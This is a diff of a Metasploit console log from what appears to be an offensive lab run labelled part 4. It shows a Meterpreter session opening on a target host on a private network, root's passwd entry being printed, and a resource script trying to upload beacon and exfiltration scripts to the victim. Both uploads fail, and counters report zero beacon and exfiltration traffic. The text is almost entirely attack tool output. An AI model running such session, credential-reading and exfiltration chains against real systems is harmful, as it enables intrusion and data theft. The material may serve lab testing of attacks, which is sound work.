@@ -1,4 +1,14 @@
-[*] Exploit completed, but no session was created.
-[*] Sending stage (1079144 bytes) to 192.168.56.20
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:45412) at 2026-12-26 08:15:08 -0500
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:40579) at 2026-12-26 11:57:40 -0500
+root:x:0:0:root:/root:/bin/bash
+resource (/tmp/p4/chain.rc)> sessions -i 1 -c "upload /tmp/p4/beacon.sh /tmp/beacon.sh"
+[*] Running 'upload /tmp/p4/beacon.sh /tmp/beacon.sh' on meterpreter session 1 (192.168.56.20)
+/bin/sh: 1: upload: not found
+resource (/tmp/p4/chain.rc)> sessions -i 1 -c "upload /tmp/p4/exfil.sh /tmp/exfil.sh"
+[*] Running 'upload /tmp/p4/exfil.sh /tmp/exfil.sh' on meterpreter session 1 (192.168.56.20)
+/bin/sh: 1: upload: not found
 foothold sessions: 1
+beacon connections observed on the attacker: 0
+0
+beacon bytes on the attacker: 0
+exfil bytes received on the attacker: 0
+=== END PART 4 ===
